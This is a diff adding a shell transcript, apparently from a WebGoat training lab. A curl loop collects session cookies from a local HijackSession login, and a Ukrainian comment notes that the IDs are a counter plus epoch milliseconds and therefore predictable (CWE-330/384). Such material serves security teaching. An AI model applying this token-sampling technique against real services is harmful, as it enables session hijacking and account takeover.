@@ -1,0 +1,13 @@
+$ for i in 1 2 3 4 5; do
+    curl -s -b jar.txt -i -d 'username=&password=' \
+         http://127.0.0.1:18080/WebGoat/HijackSession/login \
+    | grep -i set-cookie
+  done
+Set-Cookie: hijack_cookie=1027604413692155081-1797546295313
+Set-Cookie: hijack_cookie=1027604413692155082-1797546295338
+Set-Cookie: hijack_cookie=1027604413692155084-1797546295359
+Set-Cookie: hijack_cookie=1027604413692155085-1797546295382
+Set-Cookie: hijack_cookie=1027604413692155087-1797546295406
+
+# ідентифікатор сесії = {лічильник}-{epoch_millis} – повністю
+# передбачуваний, екстраполюється зі зразків (CWE-330/384)
